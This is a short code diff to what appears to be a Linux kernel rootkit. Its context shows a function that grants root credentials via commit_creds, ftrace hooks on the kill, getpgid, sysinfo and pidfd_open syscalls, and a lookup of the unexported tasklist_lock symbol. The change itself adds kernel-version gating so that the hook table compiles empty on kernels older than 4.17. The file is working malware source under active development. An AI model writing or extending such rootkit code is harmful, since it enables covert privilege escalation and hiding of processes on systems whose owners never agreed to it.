@@ -289,6 +289,7 @@ static notrace void SpawnRoot(void)
     commit_creds(newcredentials);
 }
 
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_kill", hook_kill, &orig_kill),
     HOOK("__x64_sys_getpgid", hook_getpgid, &orig_getpgid),
@@ -301,6 +302,12 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_sysinfo", hook_sysinfo, &orig_sysinfo),
     HOOK("__x64_sys_pidfd_open", hook_pidfd_open, &orig_pidfd_open),
 };
+#else
+/* <4.17: bodies are ftrace-style — registered but inert would crash
+ * (NULL RIP, serial-verified). Gated empty until per-hook conversion
+ * (P6). See docs/KPROBE_BACKEND.md. */
+static struct ftrace_hook hooks[0];
+#endif
 
 notrace int become_root_init(void) {
     sd_tasklist_lock = (rwlock_t *)resolve_sym("tasklist_lock");
